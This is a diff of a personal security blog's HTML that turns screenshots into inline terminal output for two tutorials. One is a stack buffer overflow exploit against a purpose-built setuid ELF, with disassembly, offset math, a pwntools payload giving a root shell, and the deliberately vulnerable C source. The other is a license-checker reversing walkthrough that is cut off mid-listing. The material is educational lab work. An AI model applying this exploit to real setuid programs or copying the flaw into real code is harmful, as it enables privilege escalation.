@@ -33,13 +33,13 @@
                 <a href="about.html">About</a>
             </div>
             <div class="nav">
-                <a href="https://github.com/wmi">Github</a>
+                <a href="https://github.com/webRemi">Github</a>
                 <a href="https://www.linkedin.com/in/remi-cantigneaux">LinkedIn</a>
-                <a href="mailto:webcnremi@gmail.com">Contact</a>
+                <a href="mailto:cantigneaux.r@gmail.com">Contact</a>
             </div>
         </fieldset>
         <fieldset>
-            <h1>Kerberoasting 1: When the AES salt misleads you.</h1>
+            <h1>Kerberoasting 1: AES salt case mismatch.</h1>
             <p class="date">Written on 2026-12-01</p>
             <h2>Resume</h2>
             <p>Cracking a Kerberos TGS AES256 hash that looked uncrackable, until we found the real problem was the salt case, not the password.</p>
@@ -152,49 +152,190 @@
                 <p>You can download the binary here: <a href="https://github.com/webRemi/Exploit/blob/main/exploit1/vuln">vuln</a></p>
                 <h2>Process</h2>
                 <p>It is always important to use the 'file' command to know the type of file going under analyze. We can see that it is an ELF x64 program.</p>
-                <!--IN the end-->
-                <div class="project-image">
-                    <img src="assets/posts/exploit/file.png">
+                <div class="code">
+                    <div class="command">
+                        <p>(.venv) asx@cortex:~/exploit$ file vuln</p>
+                    </div>
+                    <div class="output">
+                        <pre>vuln: setuid ELF 64-bit LSB executable, x86-64, version 1 (SYSV), dynamically linked, interpreter /lib64/ld-linux-x86-64.so.2, BuildID[sha1]=591dabed58f59e0bcb9e68cace32a7742994f73c, for GNU/Linux 3.2.0, not stripped</pre>
+                    </div>
                 </div>
                 <p>A good habit is to inspect the file static before running it.</p>
                 <p>We will run the program in our sandbox and see what happens.</p>
-                <div class="project-image">
-                    <img src="assets/posts/exploit/test.png">
+                <div class="code">
+                    <div class="command">
+                        <p>(.venv) asx@cortex:~/exploit$ ./vuln</p>
+                    </div>
+                    <div class="output">
+                        <pre>test
+Hello test</pre>
+                    </div>
                 </div>
                 <p>It seems that the program read the word we entered and send us a Hello, with our word as argument.</p>
                 <p>Let's analyze this more in deep.</p>
-                <div class="project-image">
-                    <img src="assets/posts/exploit/analyze.png">
+                <div class="code">
+                    <div class="command">
+                        <p>[0x00401146]&gt; pdf</p>
+                    </div>
+                    <div class="output">
+                        <pre>            ;-- rax:
+            ;-- rip:
+            ; DATA XREF from entry0 @ 0x401074(r)
+┌ 73: int main (int argc, char **argv, char **envp);
+│ afv: vars(1:sp[0x108..0x108])
+│           0x00401146 b    55             push rbp
+│           0x00401147      4889e5         mov rbp, rsp
+│           0x0040114a      4881ec0001..   sub rsp, 0x100
+│           0x00401151      488d8500ff..   lea rax, [var_100h]
+│           0x00401158      ba90010000     mov edx, 0x190              ; 400
+│           0x0040115d      4889c6         mov rsi, rax
+│           0x00401160      bf00000000     mov edi, 0
+│           0x00401165      e8d6feffff     call sym.imp.read           ; ssize_t read(int fildes, void *buf, size_t nbyte)
+│           0x0040116a      488d8500ff..   lea rax, [var_100h]
+│           0x00401171      4889c6         mov rsi, rax
+│           0x00401174      488d05890e..   lea rax, str.Hello__s_n     ; 0x402004 ; "Hello %s\n"
+│           0x0040117b      4889c7         mov rdi, rax
+│           0x0040117e      b800000000     mov eax, 0
+│           0x00401183      e8a8feffff     call sym.imp.printf         ; int printf(const char *format)
+│           0x00401188      b800000000     mov eax, 0
+│           0x0040118d      c9             leave
+└           0x0040118e      c3             ret</pre>
+                    </div>
                 </div>
                 <p>Using r2 we can observe that the main program allocates a buffer, takes input using the read function and then print Hello and input as printf argument.</p>
                 <p>The logic next step when analyzing program is to have an overview of the different functions. We see the shell function who is really weird.</p>
-                <div class="project-image">
-                    <img src="assets/posts/exploit/functions.png">
+                <div class="code">
+                    <div class="command">
+                        <p>[0x00401146]&gt; afl</p>
+                    </div>
+                    <div class="output">
+                        <pre data-hl="12">0x00401030    1      6 sym.imp.printf
+0x00401040    1      6 sym.imp.read
+0x00401050    1      6 sym.imp.execve
+0x00401060    1     33 entry0
+0x004010a0    4     31 sym.deregister_tm_clones
+0x004010d0    4     49 sym.register_tm_clones
+0x00401110    3     32 entry.fini0
+0x00401140    1      6 entry.init0
+0x004011b0    1      9 sym._fini
+0x00401090    1      1 sym._dl_relocate_static_pie
+0x00401146    1     73 main
+0x0040118f    1     32 sym.shell
+0x00401000    3     23 sym._init</pre>
+                    </div>
                 </div>
                 <p>The shell function seems to call execve and pass the argument /bin/bash. But what is execve a quick look at the man pages can tell us the truth about this function.</p>
-                <div class="project-image">
-                    <img src="assets/posts/exploit/shell.png">
+                <div class="code">
+                    <div class="command">
+                        <p>[0x0040118e]&gt; s @sym.shell</p>
+                    </div>
+                    <div class="output">
+                        <pre>0x40118f</pre>
+                    </div>
+                    <div class="command">
+                        <p>[0x0040118f]&gt; pdf</p>
+                    </div>
+                    <div class="output">
+                        <pre data-hl="6,8,16">┌ 68: sym.shell ();
+│ afv: vars(3:sp[0x18..0x28])
+│           0x0040118f      55             push rbp
+│           0x00401190      4889e5         mov rbp, rsp
+│           0x00401193      4883ec20       sub rsp, 0x20
+│           0x00401197      488d05700e..   lea rax, str._bin_bash      ; 0x40200e ; "/bin/bash"
+│           0x0040119e      488945e0       mov qword [var_20h], rax
+│           0x004011a2      488d056f0e..   lea rax, [0x00402018]       ; "-p"
+│           0x004011a9      488945e8       mov qword [var_18h], rax
+│           0x004011ad      48c745f000..   mov qword [var_10h], 0
+│           0x004011b5      488d45e0       lea rax, [var_20h]
+│           0x004011b9      ba00000000     mov edx, 0
+│           0x004011be      4889c6         mov rsi, rax
+│           0x004011c1      488d05460e..   lea rax, str._bin_bash      ; 0x40200e ; "/bin/bash"
+│           0x004011c8      4889c7         mov rdi, rax
+│           0x004011cb      e880feffff     call sym.imp.execve
+│           0x004011d0      90             nop
+│           0x004011d1      c9             leave
+└           0x004011d2      c3             ret</pre>
+                    </div>
                 </div>
                 <p>The man page for execve.</p>
-                <div class="project-image">
-                    <img src="assets/posts/exploit/man.png">
+                <div class="code">
+                    <div class="command">
+                        <p>(.venv) asx@cortex:~$ man execve</p>
+                    </div>
                 </div>
                 <p>We can see that execve is a syscall who take the path of what should be executed as argument. In our case /bin/bash. This clearly means that we can have a shell if we are able to execute the shell function.</p>
-                <div class="project-image">
-                    <img src="assets/posts/exploit/syscall.png">
+                <div class="code">
+                    <div class="output">
+                        <pre data-hl="12">execve(2)                      System Calls Manual                      execve(2)
+
+NAME
+       execve - execute program
+
+LIBRARY
+       Standard C library (libc, -lc)
+
+SYNOPSIS
+       #include &lt;unistd.h&gt;
+
+       int execve(const char *pathname, char *const _Nullable argv[],
+                  char *const _Nullable envp[]);
+
+DESCRIPTION
+       execve()  executes  the program referred to by pathname.  This causes the program that is cur-
+       rently being run by the calling process to be replaced with a new program, with newly initial-
+       ized stack, heap, and (initialized and uninitialized) data segments.
+
+       pathname must be either a binary executable, or a script starting with a line of the form:
+
+           #!interpreter [optional-arg]
+
+       For details of the latter case, see "Interpreter scripts" below.
+
+       argv  is  an  array of pointers to strings passed to the new program as its command-line argu-
+       ments.  By convention, the first of these strings (i.e., argv[0]) should contain the  filename
+       associated with the file being executed.  The argv array must be terminated by a NULL pointer.
+       (Thus, in the new program, argv[argc] will be NULL.)
+
+       envp is an array of pointers to strings, conventionally  of  the  form  key=value,  which  are
+       passed  as  the  environment  of the new program.  The envp array must be terminated by a NULL
+       pointer.</pre>
+                    </div>
                 </div>
                 <p>But... Let's have another look to the file...</p>
-                <div class="project-image">
-                    <img src="assets/posts/exploit/setuid.png">
+                <div class="code">
+                    <div class="command">
+                        <p>(.venv) asx@cortex:~/exploit$ ls -la vuln</p>
+                    </div>
+                    <div class="output">
+                        <pre data-hl="1">-rwsr-xr-x 1 root root 15912 nov 30 19:36 vuln</pre>
+                    </div>
                 </div>
                 <p>Wait... The binary file is has the setuid bit set, this means by exploiting it we could gain root privileges. Since the file will run under the privileges of his owner in our case root. This will so call execve who will execute /bin/bash and this will drop us a root shell.</p>
                 <p>Before doing anything we will analyze current protections. I will use checksec tool for this.</p>
-                <div class="project-image">
-                    <img src="assets/posts/exploit/protections.png">
+                <div class="code">
+                    <div class="command">
+                        <p>(.venv) asx@cortex:~/exploit$ checksec --file vuln</p>
+                    </div>
+                    <div class="output">
+                        <pre data-hl="5">[*] '/home/asx/exploit/vuln'
+    Arch:       amd64-64-little
+    RELRO:      Partial RELRO
+    Stack:      No canary found
+    NX:         NX enabled
+    PIE:        No PIE (0x400000)
+    Stripped:   No</pre>
+                    </div>
                 </div>
                 <p>Perfect, seems the only protection is NX who stands for No-Executable Stack, since we will not executing injected shellcode we dont care about this one for now.</p>
-                <div class="project-image">
-                    <img src="assets/posts/exploit/overflow.png">
+                <div class="code">
+                    <div class="command">
+                        <p>(.venv) asx@cortex:~/exploit$ python -c 'print("A"*400)' | ./vuln</p>
+                    </div>
+                    <div class="output">
+                        <pre data-hl="3">Hello AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
+
+Segmentation fault</pre>
+                    </div>
                 </div>
                 <p>Let's try to enter a enormous amount of A to trigger a seg fault by overflowing the buffer.</p>
                 <p>We successfully overwriting the buffer, we will now need 3 informations to exploit the program.</p>
@@ -205,58 +346,246 @@
                 <p>Let's hunt theses 3 addresses.</p>
                 <h2>The input buffer</h2>
                 <p>To obtain the input buffer address there multiple ways, my favorite is to break after the read call and to analyze the stack.</p>
-                <div class="project-image">
-                    <img src="assets/posts/exploit/inputBuffer.png">
+                <div class="code">
+                    <div class="command">
+                        <p>[0x00401146]&gt; pdf</p>
+                    </div>
+                    <div class="output">
+                        <pre data-hl="14">            ;-- rax:
+            ;-- rip:
+            ; DATA XREF from entry0 @ 0x401074(r)
+┌ 73: int main (int argc, char **argv, char **envp);
+│ afv: vars(1:sp[0x108..0x108])
+│           0x00401146 b    55             push rbp
+│           0x00401147      4889e5         mov rbp, rsp
+│           0x0040114a      4881ec0001..   sub rsp, 0x100
+│           0x00401151      488d8500ff..   lea rax, [var_100h]
+│           0x00401158      ba90010000     mov edx, 0x190              ; 400
+│           0x0040115d      4889c6         mov rsi, rax
+│           0x00401160      bf00000000     mov edi, 0
+│           0x00401165      e8d6feffff     call sym.imp.read           ; ssize_t read(int fildes, void *buf, size_t nbyte)
+│           0x0040116a      488d8500ff..   lea rax, [var_100h]         &lt;-- break
+│           0x00401171      4889c6         mov rsi, rax
+│           0x00401174      488d05890e..   lea rax, str.Hello__s_n     ; 0x402004 ; "Hello %s\n"
+│           0x0040117b      4889c7         mov rdi, rax
+│           0x0040117e      b800000000     mov eax, 0
+│           0x00401183      e8a8feffff     call sym.imp.printf         ; int printf(const char *format)
+│           0x00401188      b800000000     mov eax, 0
+│           0x0040118d      c9             leave
+└           0x0040118e      c3             ret</pre>
+                    </div>
+                    <div class="command">
+                        <p>[0x00401146]&gt; db 0x0040116a</p>
+                    </div>
+                    <div class="command">
+                        <p>[0x00401146]&gt; dc</p>
+                    </div>
+                    <div class="output">
+                        <pre>AAAAAAAAAA
+INFO: hit breakpoint at: 0x40116a</pre>
+                    </div>
+                    <div class="command">
+                        <p>[0x00401146]&gt; x @ rsp</p>
+                    </div>
+                    <div class="output">
+                        <pre data-hl="2">- offset -       F0F1 F2F3 F4F5 F6F7 F8F9 FAFB FCFD FEFF  0123456789ABCDEF
+0x7ffecc4f6af0  4141 4141 4141 4141 4141 0a00 0000 0000  AAAAAAAAAA......   &lt;-- input buffer
+0x7ffecc4f6b00  0200 0000 0000 0000 0e00 0000 0000 0080  ................
+0x7ffecc4f6b10  0000 0000 0000 0000 0000 0000 0000 0000  ................</pre>
+                    </div>
                 </div>
                 <p>Input buffer = 0x7ffecc4f6af0</p>
                 <h2>The return address</h2>
                 <p>To obtain the return address there also a way i love a lot, by breaking at ret and analyzing the stack pointer you can obtain this return address.</p>
-                <div class="project-image">
-                    <img src="assets/posts/exploit/returnAddress.png">
+                <div class="code">
+                    <div class="command">
+                        <p>[0x00401146]&gt; pdf</p>
+                    </div>
+                    <div class="output">
+                        <pre data-hl="21">            ; DATA XREF from entry0 @ 0x401074(r)
+┌ 73: int main (int argc, char **argv, char **envp);
+│ afv: vars(1:sp[0x108..0x108])
+│           0x00401146 b    55             push rbp
+│           0x00401147      4889e5         mov rbp, rsp
+│           0x0040114a      4881ec0001..   sub rsp, 0x100
+│           0x00401151      488d8500ff..   lea rax, [var_100h]
+│           0x00401158      ba90010000     mov edx, 0x190              ; rdx
+│           0x0040115d      4889c6         mov rsi, rax
+│           0x00401160      bf00000000     mov edi, 0
+│           0x00401165      e8d6feffff     call sym.imp.read           ; ssize_t read(int fildes, void *buf, size_t nbyte)
+│           ;-- rip:
+│           0x0040116a b    488d8500ff..   lea rax, [var_100h]
+│           0x00401171      4889c6         mov rsi, rax
+│           0x00401174      488d05890e..   lea rax, str.Hello__s_n     ; 0x402004 ; "Hello %s\n"
+│           0x0040117b      4889c7         mov rdi, rax
+│           0x0040117e      b800000000     mov eax, 0
+│           0x00401183      e8a8feffff     call sym.imp.printf         ; int printf(const char *format)
+│           0x00401188      b800000000     mov eax, 0
+│           0x0040118d      c9             leave
+└           0x0040118e      c3             ret                         &lt;-- break</pre>
+                    </div>
+                    <div class="command">
+                        <p>[0x00401146]&gt; db 0x0040118e</p>
+                    </div>
+                    <div class="command">
+                        <p>[0x00401146]&gt; dc</p>
+                    </div>
+                    <div class="output">
+                        <pre>Hello AAAAAAAAAA
+
+INFO: hit breakpoint at: 0x40118e</pre>
+                    </div>
+                    <div class="command">
+                        <p>[0x0040118e]&gt; dr rsp</p>
+                    </div>
+                    <div class="output">
+                        <pre data-hl="1">0x7ffecc4f6bf8   &lt;-- return address</pre>
+                    </div>
                 </div>
                 <p>Return address = 0x7ffecc4f6bf8</p>
                 <h2>Calculating the offset</h2>
                 <p>To calculate the offset i use a homemade program written in C who is a simple hex calculator. This is really useful in multiple tasks.</p>
                 <p>This famous tool can be downloaded here <a href="https://github.com/webRemi/hexaCalc">HexaCalc</a></p>
-                <div class="project-image">
-                    <img src="assets/posts/exploit/hexaCalc.png">
+                <div class="code">
+                    <div class="command">
+                        <p>(.venv) asx@cortex:~$ calc 0x7ffecc4f6bf8 - 0x7ffecc4f6af0</p>
+                    </div>
+                    <div class="output">
+                        <pre>0x108</pre>
+                    </div>
+                    <div class="command">
+                        <p>(.venv) asx@cortex:~$ rax2 0x108</p>
+                    </div>
+                    <div class="output">
+                        <pre>264</pre>
+                    </div>
                 </div>
                 <p>The offset is obtained by calculating the return address minus the input buffer address.</p>
                 <p>Its then needed to convert the hexadecimal in decimal you can use rax2 who do an awesome work. I greatly advise you to add rax2 in your arsenal.</p>
                 <p>Offset = 108</p>
                 <h2>The shell address</h2>    
                 <p>Since protections like PIE is disabled on this binary we can use afl from radare2 tool to get the address of the shell function. Since it is not possible to use this method when its a Position Independant Binary i will overview in next posts how to bypass PIE protected binaries.</p>
-                <div class="project-image">
-                    <img src="assets/posts/exploit/shellAddress.png">
+                <div class="code">
+                    <div class="command">
+                        <p>[0x0040118e]&gt; afl</p>
+                    </div>
+                    <div class="output">
+                        <pre data-hl="12">0x00401030    1      6 sym.imp.printf
+0x00401040    1      6 sym.imp.read
+0x00401050    1      6 sym.imp.execve
+0x00401060    1     33 entry0
+0x004010a0    4     31 sym.deregister_tm_clones
+0x004010d0    4     49 sym.register_tm_clones
+0x00401110    3     32 entry.fini0
+0x00401140    1      6 entry.init0
+0x004011b0    1      9 sym._fini
+0x00401090    1      1 sym._dl_relocate_static_pie
+0x00401146    1     73 main
+0x0040118f    1     32 sym.shell
+0x00401000    3     23 sym._init</pre>
+                    </div>
                 </div>
                 <p>A really quick way to get this is by using also objdump tool.</p>
-                <div class="project-image">
-                    <img src="assets/posts/exploit/objdump.png">
+                <div class="code">
+                    <div class="command">
+                        <p>(.venv) asx@cortex:~/exploit$ objdump -M intel -D ./vuln | grep shell</p>
+                    </div>
+                    <div class="output">
+                        <pre>000000000040118f &lt;shell&gt;:</pre>
+                    </div>
                 </div>
                 <p>Shell address = 0x000000000040118f</p>
                 <h2>Exploit</h2>
                 <p>Time to craft our exploit!</p>
                 <p>We will use iPython for this with pwntools, this way will be very fast and straightforward.</p>
                 <p>First importing pwntools and launching the program.</p>
-                <div class="project-image">
-                    <img src="assets/posts/exploit/import.png">
+                <div class="code">
+                    <div class="command">
+                        <p>(.venv) asx@cortex:~/exploit$ ipython</p>
+                    </div>
+                    <div class="output">
+                        <pre>Python 3.11.2 (main, Aug 26 2024, 07:20:54) [GCC 12.2.0]
+Type 'copyright', 'credits' or 'license' for more information
+IPython 8.29.0 -- An enhanced Interactive Python. Type '?' for help.</pre>
+                    </div>
+                    <div class="command">
+                        <p>In [1]: from pwn import *</p>
+                    </div>
+                    <div class="command">
+                        <p>In [2]: p = process("./vuln")</p>
+                    </div>
+                    <div class="output">
+                        <pre>[x] Starting local process './vuln'
+[+] Starting local process './vuln': pid 12501</pre>
+                    </div>
                 </div>
                 <p>Now we convert the shell address in a hex format.</p>
-                <div class="project-image">
-                    <img src="assets/posts/exploit/convert.png">
+                <div class="code">
+                    <div class="command">
+                        <p>In [3]: # Converting the address to hexadecimal format so we could use p64() to include it to the payload in correct byte format</p>
+                    </div>
+                    <div class="command">
+                        <p>In [4]: address = "40118f"</p>
+                    </div>
+                    <div class="command">
+                        <p>In [5]: addressHex = int(address, 16)</p>
+                    </div>
                 </div>
                 <p>We use the p64() cause this will reverse the address to little-endian and 8 bytes address format such as 0x8f11400000000000, if you not use p64() from pwntools be sure to remember the correct formatting.</p>
-                <div class="project-image">
-                    <img src="assets/posts/exploit/payload.png">
+                <div class="code">
+                    <div class="command">
+                        <p>In [6]: # Crafting the payload</p>
+                    </div>
+                    <div class="command">
+                        <p>In [7]: payload = b"A"*264 + p64(addressHex)</p>
+                    </div>
+                    <div class="command">
+                        <p>In [8]: print(f"Sending payload: {payload}")</p>
+                    </div>
+                    <div class="output">
+                        <pre>Sending payload: b'AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA\x8f\x11@\x00\x00\x00\x00\x00'</pre>
+                    </div>
+                    <div class="command">
+                        <p>In [9]: p.send(payload)</p>
+                    </div>
                 </div>
                 <p>Finally we will interact with the process to be able to use the shell dropped.</p>
-                <div class="project-image">
-                    <img src="assets/posts/exploit/root.png">
+                <div class="code">
+                    <div class="command">
+                        <p>In [18]: p.interactive()</p>
+                    </div>
+                    <div class="output">
+                        <pre data-hl="4,5,6,8,9">[*] Switching to interactive mode
+Hello AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA@
+id
+uid=1000(asx) gid=1000(asx) euid=0(root) groups=1000(asx),24(cdrom),25(floppy),29(audio),30(dip),44(video),46(plugdev),100(users),106(netdev),111(bluetooth),113(lpadmin),116(scanner)
+whoami
+root
+ls /root
+ls -l /root
+total 0</pre>
+                    </div>
                 </div>
                 <p>We are now root! Congrats we exploited our first stack buffer overflow on x86_64 elf.</p>
                 <p>Here is the code we exploited.</p>
-                <div class="project-image">
-                    <img src="assets/posts/exploit/code.png">
+                <div class="code">
+                    <div class="output">
+                        <pre data-lang="c">#include &lt;stdio.h&gt;
+#include &lt;unistd.h&gt;
+
+void shell();
+
+int main(){
+    char buffer[256];
+    read(0, buffer, 400);
+    printf("Hello %s\n", buffer);
+    return 0;
+}
+
+void shell() {
+  execve("/bin/bash", (char *[]){"/bin/bash", "-p", NULL}, NULL);
+}</pre>
+                    </div>
                 </div>
                 <p>You can download the source code here: <a href="https://github.com/webRemi/Exploit/blob/main/exploit1/vuln.c">vuln.c</a></p>
                 <h2>Attention</h2>
@@ -286,204 +615,1211 @@
                 <p>You can download the binary here: <a href="https://github.com/webRemi/Reversing/blob/main/reversing1/licenseChecker">licenseChecker</a></p>
                 <h2>Process</h2>
                 <p>It is always important to use the 'file' command to know the type of file going under analyze. We can see that it is an ELF x64 program.</p>
-                <!--IN the end-->
-                <div class="project-image">
-                    <img src="assets/posts/reversing/file.png">
+                <div class="code">
+                    <div class="command">
+                        <p>asx@cortex:~/reversing$ file licenseChecker</p>
+                    </div>
+                    <div class="output">
+                        <pre>licenseChecker: ELF 64-bit LSB pie executable, x86-64, version 1 (SYSV), dynamically linked, interpreter /lib64/ld-linux-x86-64.so.2, BuildID[sha1]=bb1fa7c70efea01d18b47f975e9e661604deda34, for GNU/Linux 3.2.0, not stripped</pre>
+                    </div>
                 </div>
                 <p>It is interesting to analyze dynamically so let’s run the program. Warning: please always analyze unknown files in a sandbox so as not to be infected.</p>
                 <p>Let’s enter the test key and see what happens.</p>
-                <div class="project-image">
-                    <img src="assets/posts/reversing/test.png">
+                <div class="code">
+                    <div class="command">
+                        <p>asx@cortex:~/reversing$ ./licenseChecker</p>
+                    </div>
+                    <div class="output">
+                        <pre>&gt; Enter the license key: test
+Error: The key must be exactly 10 characters long.</pre>
+                    </div>
                 </div>
                 <p>The program seems to accept license keys of 10 characters long. Let’s test with a longer key.</p>
                 <p>Using the longerpass key we realize his disability, which brings us to the beginning. We will pass the program in dynamic analysis using the debugger.</p>
-                <div class="project-image">
-                    <img src="assets/posts/reversing/test2.png">
+                <div class="code">
+                    <div class="command">
+                        <p>asx@cortex:~/reversing$ ./licenseChecker</p>
+                    </div>
+                    <div class="output">
+                        <pre>&gt; Enter the license key: longerpass
+&gt; You entered key: longerpass
+&gt; Incorrect</pre>
+                    </div>
                 </div>
                 <p>I use Radare2 almost all the time because it is really very practical contains many features and I prefer to do as many tasks possible under terminal rather than under GUI.</p>
                 <p>Open the program in dynamic mode using the '-d' option.</p>
-                <div class="project-image">
-                    <img src="assets/posts/reversing/1.png">
+                <div class="code">
+                    <div class="command">
+                        <p>asx@cortex:~/reversing$ r2 -d ./licenseChecker</p>
+                    </div>
+                    <div class="output">
+                        <pre>WARN: Relocs has not been applied. Please use `-e bin.relocs.apply=true` or `-e bin.cache=true` next time
+ -- You can mark an offset in visual mode with the cursor and the ',' key. Later press '.' to go back</pre>
+                    </div>
+                    <div class="command">
+                        <p>[0x7f14d36bea50]&gt; aaa</p>
+                    </div>
+                    <div class="output">
+                        <pre>INFO: Analyze all flags starting with sym. and entry0 (aa)
+INFO: Analyze imports (af@@@i)
+INFO: Analyze entrypoint (af@ entry0)
+INFO: Analyze symbols (af@@@s)
+INFO: Analyze all functions arguments/locals (afva@@@F)
+INFO: Analyze function calls (aac)
+INFO: Analyze len bytes of instructions for references (aar)
+INFO: Finding and parsing C++ vtables (avrr)
+INFO: Analyzing methods (af @@ method.*)
+INFO: Recovering local variables (afva@@@F)
+INFO: Skipping type matching analysis in debugger mode (aaft)
+INFO: Propagate noreturn information (aanr)
+INFO: Use -AA or aaaa to perform additional experimental analysis</pre>
+                    </div>
                 </div>
                 <p>It is then recommended to have knowledge of all the functions contained in the program.</p>
-                <div class="project-image">
-                    <img src="assets/posts/reversing/2.png">
+                <div class="code">
+                    <div class="command">
+                        <p>[0x7f14d36bea50]&gt; afl</p>
+                    </div>
+                    <div class="output">
+                        <pre data-hl="16,17,18">0x564bd73d5030    1      6 sym.imp.puts
+0x564bd73d5040    1      6 sym.imp.strlen
+0x564bd73d5050    1      6 sym.imp.printf
+0x564bd73d5060    1      6 sym.imp.fgets
+0x564bd73d5070    1      6 sym.imp.strcmp
+0x564bd73d5080    1      6 sym.imp.fprintf
+0x564bd73d5090    1      6 sym.imp.fwrite
+0x564bd73d50a0    1      6 sym.imp.__cxa_finalize
+0x564bd73d50b0    1     33 entry0
+0x564bd73d7fc0    7   4192 reloc.__libc_start_main
+0x564bd73d50e0    4     34 sym.deregister_tm_clones
+0x564bd73d5110    4     51 sym.register_tm_clones
+0x564bd73d5150    5     54 entry.fini0
+0x564bd73d5190    1      9 entry.init0
+0x564bd73d5328    1      9 sym._fini
+0x564bd73d52aa    1     52 sym.modify_key
+0x564bd73d5199    9    273 main
+0x564bd73d52de    4     73 sym.check_key
+0x564bd73d5000    3     23 sym._init</pre>
+                    </div>
                 </div>
                 <p>3 really important functions are distinguished here: main, modify_key, check_key. We can already deduce that the program takes the key, modifies it and finally compares it with the correct key.</p>
-                <div class="project-image">
-                    <img src="assets/posts/reversing/3.png">
+                <div class="code">
+                    <div class="command">
+                        <p>[0x7f14d36bea50]&gt; db main</p>
+                    </div>
+                    <div class="command">
+                        <p>[0x7f14d36bea50]&gt; dc</p>
+                    </div>
+                    <div class="output">
+                        <pre>INFO: hit breakpoint at: 0x564bd73d5199</pre>
+                    </div>
                 </div>
                 <p>Break main and hit the breakpoint so we can analyze what's inside it.</p>
-                <div class="project-image">
-                    <img src="assets/posts/reversing/4.png">
+                <div class="code">
+                    <div class="command">
+                        <p>[0x564bd73d5199]&gt; pd</p>
+                    </div>
+                    <div class="output">
+                        <pre data-hl="19">            ;-- rax:
+            ;-- rip:
+            ; DATA XREF from entry0 @ 0x564bd73d50c4(r)
+┌ 273: int main (int argc, char **argv);
+│ `- args(rdi, rsi) vars(5:sp[0x10..0x38])
+│           0x564bd73d5199 b    55             push rbp
+│           0x564bd73d519a      4889e5         mov rbp, rsp
+│           0x564bd73d519d      4883ec30       sub rsp, 0x30
+│           0x564bd73d51a1      897ddc         mov dword [var_24h], edi ; argc
+│           0x564bd73d51a4      488975d0       mov qword [var_30h], rsi ; argv
+│           0x564bd73d51a8      488d05590e..   lea rax, str.__Enter_the_license_key: ; 0x564bd73d6008 ; "&gt; Enter the license key: "
+│           0x564bd73d51af      4889c7         mov rdi, rax
+│           0x564bd73d51b2      b800000000     mov eax, 0
+│           0x564bd73d51b7      e894feffff     call sym.imp.printf     ; int printf(const char *format)
+│           0x564bd73d51bc      488b159d2e..   mov rdx, qword [reloc.stdin] ; [0x564bd73d8060:8]=0x7f14d367ea80
+│           0x564bd73d51c3      488d45e5       lea rax, [var_1bh]
+│           0x564bd73d51c7      be0b000000     mov esi, 0xb            ; 11
+│           0x564bd73d51cc      4889c7         mov rdi, rax
+│           0x564bd73d51cf      e88cfeffff     call sym.imp.fgets      ; char *fgets(char *s, int size, FILE *stream)
+│           0x564bd73d51d4      4885c0         test rax, rax
+│       ┌─&lt; 0x564bd73d51d7      752d           jne 0x564bd73d5206
+│       │   0x564bd73d51d9      488b05a02e..   mov rax, qword [reloc.stderr] ; [0x564bd73d8080:8]=0x7f14d367f680
+│       │   0x564bd73d51e0      4889c1         mov rcx, rax
+│       │   0x564bd73d51e3      ba1f000000     mov edx, 0x1f           ; 31
+│       │   0x564bd73d51e8      be01000000     mov esi, 1
+│       │   0x564bd73d51ed      488d05340e..   lea rax, str.Error:_Failed_to_read_the_key._n ; 0x564bd73d6028 ; "Error: Failed to read the key.\n"
+│       │   0x564bd73d51f4      4889c7         mov rdi, rax
+│       │   0x564bd73d51f7      e894feffff     call sym.imp.fwrite     ; size_t fwrite(const void *ptr, size_t size, size_t nitems, FILE *stream)
+│       │   0x564bd73d51fc      b801000000     mov eax, 1
+│     ┌───&lt; 0x564bd73d5201      e9a2000000     jmp 0x564bd73d52a8
+│     │ └─&gt; 0x564bd73d5206      488d45e5       lea rax, [var_1bh]
+│     │     0x564bd73d520a      4889c7         mov rdi, rax
+│     │     0x564bd73d520d      e82efeffff     call sym.imp.strlen     ; size_t strlen(const char *s)
+│     │     0x564bd73d5212      488945f8       mov qword [var_8h], rax
+│     │     0x564bd73d5216      48837df800     cmp qword [var_8h], 0
+│     │ ┌─&lt; 0x564bd73d521b      741e           je 0x564bd73d523b
+│     │ │   0x564bd73d521d      488b45f8       mov rax, qword [var_8h]
+│     │ │   0x564bd73d5221      4883e801       sub rax, 1
+│     │ │   0x564bd73d5225      0fb64405e5     movzx eax, byte [rbp + rax - 0x1b]
+│     │ │   0x564bd73d522a      3c0a           cmp al, 0xa             ; 10</pre>
+                    </div>
                 </div>
                 <p>Now that we are inside main. A function catches our attention (fgets) that takes our license key and returns it to a variable. Let’s go down further in the program.</p>
-                <div class="project-image">
-                    <img src="assets/posts/reversing/5.png">
+                <div class="code">
+                    <div class="output">
+                        <pre data-hl="23,25,29">│     │ │   0x564bd73d522a      3c0a           cmp al, 0xa             ; 10
+│     │ ┌─&lt; 0x564bd73d522c      750d           jne 0x564bd73d523b
+│     │ │   0x564bd73d522e      488b45f8       mov rax, qword [var_8h]
